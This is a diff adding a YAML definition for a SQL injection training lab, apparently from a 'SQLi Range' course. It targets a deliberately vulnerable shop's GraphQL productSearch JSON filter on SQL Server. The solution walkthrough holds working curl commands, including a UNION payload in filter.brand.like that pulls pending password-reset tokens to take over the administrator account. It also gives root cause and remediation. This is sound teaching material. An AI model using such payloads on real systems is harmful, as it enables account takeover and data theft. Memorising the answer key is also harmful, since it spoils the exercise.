@@ -1,0 +1,109 @@
+# GQL-08 — Product search filter as JSON
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: GQL-08
+order: 48
+title: Product search filter as JSON
+category: graphql-api
+technique: union
+api: graphql
+difficulty: Advanced
+engine: mssql
+optional: true
+cwe:
+- CWE-89
+summary: A JSON-typed argument takes an object where the client sends a string.
+scenario: '<code>productSearch(filter: JSON!)</code> takes any JSON. The Next page sends <code>{"brand": "Aurevo", "maxPrice":
+  300}</code>, and a brand name is escaped properly. The resolver also accepts <code>{"brand": {"like": pattern}}</code>,
+  an older form the client no longer uses, and that one is pasted into the query unescaped.'
+objective: 'Sign in to the shop as <code>administrator</code>. There is a pending password reset for that account: its token
+  is in <code>password_resets</code> (columns <code>user_id</code>, <code>token</code>, <code>used_at</code>; the administrator
+  is <code>users.id = 1</code>). Recover it, open <code>/account/reset-password?token=…</code>, choose a new password and
+  sign in.'
+application:
+  feature: graphql.product_search
+  feature_name: 'NexaMart Next GraphQL productSearch(filter: JSON)'
+  route: POST /graphql (productSearch)
+  parameter: 'filter.brand.like (JSON scalar: an object where a name was expected)'
+  query_context: String literal in WHERE … AND p.brand LIKE '…'; 4 columns; SELECT TOP 24
+  verbose_errors: false
+  entry_point: /graphql
+completion:
+  validator: admin_session
+  condition: An authenticated session exists in this lab instance for the administrator account.
+  evidence: The shop's sign-in handler records which account a new session belongs to; a session for administrator in this
+    lab instance completes the lab.
+prerequisites:
+- 'Start the optional SQL Server profile: <code>COMPOSE_PROFILES=mssql</code> in <code>.env</code>, then <code>./nexamart
+  up</code>.'
+- curl, or the shop's query explorer at <code>/next/explorer</code>.
+- UNI-04 helps.
+learning_objectives:
+- Send variables whose JSON type differs from what the client sends (an object instead of a string).
+- UNION on SQL Server, where column types must match.
+accounts:
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- 'A quote in <code>brand</code> is handled: no error, just no results. Read the field''s description in the schema.'
+- '<code>{"brand": {"like": "Aur%"}}</code> is accepted. Put a quote in the pattern.'
+- 'Four columns: id, sku, name, price. NULL fits any of them.'
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the API answers from the live store, not your lab. (If you sign in later, copy the cookie again: signing in changes
+      it.)'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'The Next page''s search, then a quote in the brand: escaped, so just no results:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "query($f: JSON!) { productSearch(filter: $f) { id sku name price } }",
+       "variables": {"f": {"brand": "Aurevo'", "maxPrice": 300}}}
+      JSON
+  - text: 'The field''s description (introspection) mentions <code>{like: pattern}</code>. An object works, and a quote
+      in it breaks the query:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "query($f: JSON!) { productSearch(filter: $f) { id sku name price } }",
+       "variables": {"f": {"brand": {"like": "Aur%'"}}}}
+      JSON
+  - text: 'Append a UNION that reads the pending reset tokens with their usernames:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "query($f: JSON!) { productSearch(filter: $f) { id sku name price } }",
+       "variables": {"f": {"brand": {"like": "x' UNION SELECT NULL,u.username,r.token,NULL FROM password_resets r JOIN users u ON u.id=r.user_id WHERE r.used_at IS NULL--"}}}}
+      JSON
+  - text: A product whose <code>sku</code> is <code>administrator</code> has the token as its <code>name</code>.
+  - text: Open <code>/account/reset-password?token=…</code> in the launched tab with the token, choose a new password and
+      sign in as <code>administrator</code>. Solved.
+source_to_sink:
+- 'Source: filter.brand.like (JSON scalar) — sent to POST /graphql (productSearch).'
+- 'Feature: NexaMart Next GraphQL productSearch(filter: JSON).'
+- 'The JSON scalar accepts any JSON; the resolver escapes a brand string but not the {like: …} object form.'
+- While this lab runs in vulnerable mode the resolver dispatches to product_search() in vulnerable/api_graphql.py; otherwise
+  the parameterised filtered_product_search() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE … AND p.brand LIKE ''…''; 4 columns) and executed
+  by Database.raw() on SQL Server 2022, as this lab''s own least-privilege account.'
+- 'Observed: An authenticated session exists in this lab instance for the administrator account.'
+root_cause: 'A JSON scalar gives up GraphQL''s type checking: the server receives whatever shape the client sends. The resolver
+  escaped the shape the client uses and string-built the one it forgot about.'
+remediation: 'Use typed input objects instead of a JSON scalar, and bind every value as a driver parameter, as filtered_product_search()
+  in repositories/api.py does for both forms. Defence in depth: a least-privilege database account per application, statement
+  timeouts and generic error messages.'
+engine_notes: 'SQL Server checks UNION column types: NULL fits any column, text must go in a text column.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the SQL Server 2022 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up,
+    so any shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution
+    viewed) is kept.
+code:
+  vulnerability: NXV-GQL-08
+  vulnerable: nexamart.storefront.vulnerable.api_graphql.product_search
+  secure: nexamart.storefront.repositories.api.filtered_product_search
+regression_test: tests/test_labs.py::x_gql08
